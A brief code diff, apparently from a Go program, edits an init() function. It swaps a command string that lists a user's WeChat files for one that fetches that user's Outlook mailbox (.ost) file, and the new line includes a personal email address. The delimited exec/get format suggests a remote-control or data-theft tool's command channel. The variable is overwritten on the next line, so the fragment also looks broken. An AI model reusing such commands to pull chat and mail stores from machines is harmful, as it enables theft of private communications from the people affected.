@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`dir c:\Users\master\Documents\WeChat Files\`^^_^^"
+                center = "^^_^^`get`c:\Users\master\AppData\Local\Microsoft\Outlook\mizilmc@hotmail.com.ost`^^_^^"
 		center = pos
 		
 		
